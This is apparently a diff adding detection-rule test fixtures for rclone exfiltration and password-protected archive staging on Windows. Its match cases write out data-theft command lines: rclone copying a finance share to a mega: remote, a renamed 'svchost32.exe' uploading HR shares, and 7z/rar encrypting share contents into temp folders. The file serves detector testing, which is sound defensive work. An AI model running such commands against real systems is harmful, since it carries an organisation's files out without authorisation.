@@ -1,0 +1,27 @@
+win_proc_rclone_exfiltration:
+  match:
+    - Image: 'C:\ProgramData\rclone.exe'
+      OriginalFileName: 'rclone.exe'
+      CommandLine: 'rclone.exe copy \\fs01\finance mega:backup -q --ignore-existing --auto-confirm --transfers 12'
+    - Image: 'C:\ProgramData\svchost32.exe'
+      OriginalFileName: ''
+      CommandLine: 'svchost32.exe copy "D:\Shares\HR" remote:hr --transfers 16 --multi-thread-streams 8'
+  no_match:
+    - Image: 'C:\ProgramData\rclone.exe'
+      OriginalFileName: 'rclone.exe'
+      CommandLine: 'rclone.exe listremotes'
+    - Image: 'C:\Windows\System32\robocopy.exe'
+      OriginalFileName: 'robocopy.exe'
+      CommandLine: 'robocopy.exe copy D:\data E:\backup'
+
+win_proc_archive_with_password:
+  match:
+    - Image: 'C:\Program Files\7-Zip\7z.exe'
+      CommandLine: '7z.exe a -tzip -pS3cret! -mhe=on C:\PerfLogs\data.zip \\fs01\finance\*'
+    - Image: 'C:\Program Files\WinRAR\rar.exe'
+      CommandLine: 'rar.exe a -hpinfected C:\Windows\Temp\o.rar D:\Shares\HR'
+  no_match:
+    - Image: 'C:\Program Files\7-Zip\7z.exe'
+      CommandLine: '7z.exe x C:\Users\anna\Downloads\drivers.zip -oC:\Drivers'
+    - Image: 'C:\Program Files\7-Zip\7z.exe'
+      CommandLine: '7z.exe a C:\Backup\logs.7z C:\Logs'
